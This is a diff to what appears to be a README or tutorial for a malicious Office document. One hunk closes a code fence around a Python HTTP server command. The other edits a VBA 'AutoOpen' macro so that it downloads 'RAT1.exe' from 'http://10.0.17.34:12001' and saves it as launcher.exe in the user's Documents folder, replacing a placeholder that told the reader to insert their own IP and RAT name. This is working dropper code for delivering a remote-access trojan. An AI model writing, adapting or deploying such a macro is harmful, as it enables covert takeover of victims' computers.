@@ -51,6 +51,7 @@ run
 
 ```shell
 python3 -m http.server 8000
+```
 
 <img width="1324" height="945" alt="image" src="https://github.com/user-attachments/assets/51b2f802-8ce9-4a32-9944-b34421767fe0" />
 
@@ -65,7 +66,7 @@ Sub AutoOpen()
     
     ' --- CONFIGURATION ---
     ' REPLACE THIS WITH YOUR ACTUAL IP ADDRESS AND RAT NAME
-    strURL = "http://YOUR_ACTUAL_IP:PORT/RAT.exe"
+    strURL = "http://10.0.17.34:12001/RAT1.exe"
     strPath = Environ("USERPROFILE") & "\Documents\launcher.exe"
     ' ---------------------
 
